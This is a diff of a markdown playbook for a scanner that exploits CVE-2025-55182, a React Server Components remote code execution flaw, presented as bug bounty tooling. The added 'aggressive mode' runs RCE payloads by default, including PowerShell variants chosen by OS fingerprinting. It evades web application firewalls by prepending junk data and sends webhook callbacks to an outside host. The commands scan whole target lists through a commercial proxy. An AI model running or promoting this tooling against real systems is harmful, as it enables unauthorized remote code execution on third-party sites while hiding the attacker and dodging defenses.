@@ -1,19 +1,51 @@
-# React2Shell PoC Testing Playbook v2.18
+# React2Shell PoC Testing Playbook v2.19
 
-**Version:** v2.18 | **Updated:** December 6, 2025
+**Version:** v2.19 | **Updated:** December 8, 2025
 
 Safe proof-of-concept commands for demonstrating CVE-2025-55182 (React Server Components RCE) to bug bounty programs.
 
 ---
 
-## Quick Start
+## v2.19 Changes - AGGRESSIVE MODE
 
-**1. Set proxy (if needed):**
+The scanner now includes **active RCE payload testing by default**:
+
+- **Multiple payload variants**: Assetnote math calc, lachlan2k POCs, PowerShell
+- **OS fingerprinting**: Auto-detects Windows/Linux and uses appropriate payloads
+- **WAF bypass**: Junk data prepending (128KB) to evade WAF inspection
+- **Stop-on-RCE**: Scanning stops immediately when RCE is confirmed
+- **Callback verification**: Webhook support for definitive proof
+
+**New Environment Variables:**
 ```bash
-export PROXY="http://username:password@p.webshare.io:80"
+export CALLBACK_URL="https://webhook.site/YOUR-ID"  # For RCE verification
 ```
 
-**2. Run these commands:**
+---
+
+## Quick Start
+
+**1. Set environment variables:**
+```bash
+export PROXY="http://username:password@p.webshare.io:80"
+export CALLBACK_URL="https://webhook.site/YOUR-ID"  # Optional but recommended
+```
+
+**2. Scan targets (aggressive mode - default):**
+```bash
+# Full aggressive scan with RCE payload testing
+python3 react_scanner_proxy.py -f targets.txt --proxy "$PROXY"
+
+# With callback for definitive RCE proof
+python3 react_scanner_proxy.py -f targets.txt --proxy "$PROXY" --callback "$CALLBACK_URL"
+```
+
+**3. Safe mode (indicator-only, no RCE execution):**
+```bash
+python3 react_scanner_proxy.py -f targets.txt --proxy "$PROXY" --safe-mode
+```
+
+**4. Individual target PoC testing:**
 ```bash
 # Step 1: Validate vulnerability
 python3 safe_poc_validator.py -u https://target.com -o validation_evidence.json
